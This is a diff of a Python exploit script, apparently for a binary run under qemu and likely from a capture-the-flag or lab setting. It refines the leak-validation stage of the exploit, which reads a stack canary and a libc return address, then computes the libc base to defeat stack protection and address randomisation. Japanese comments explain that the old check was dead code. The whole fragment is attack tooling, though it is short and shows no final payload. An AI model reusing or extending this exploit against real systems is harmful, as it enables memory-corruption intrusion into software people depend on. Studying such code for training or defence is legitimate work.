@@ -57,10 +57,19 @@ def attempt(libc):
         libc_ret = int(libcret_s, 16)
     except Exception:
         p.kill(); os.close(m); os.close(s); return None, "leak parse"
-    if canary & 0xFF != 0 or libc_ret >> 40 == 0x7FFF:    # canary は LSB=00, libc は非スタック
+    if canary & 0xFF != 0:            # canary の LSB は 00
         p.kill(); os.close(m); os.close(s); return None, "leak sanity"
 
-    libc.address = libc_base(p.pid)   # ゲストの libc は qemu プロセスの maps から取る
+    libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
+    if libc_addr is None:
+        p.kill(); os.close(m); os.close(s); return None, "no libc base"
+    # リークした戻り先が libc の内側にあること。以前は `libc_ret >> 40 == 0x7FFF` で
+    # 判定していたが、0x7fff... でも 0x7f になるので**決して真にならない**死んだ検査だった
+    # （スタックも libc も 0x7f 帯なので、上位バイトでは区別できない）。
+    if not (0 <= libc_ret - libc_addr < 0x400000):
+        p.kill(); os.close(m); os.close(s); return None, "leak outside libc"
+
+    libc.address = libc_addr
     if libc.address & 0xFFF:
         p.kill(); os.close(m); os.close(s); return None, "base unaligned"
 
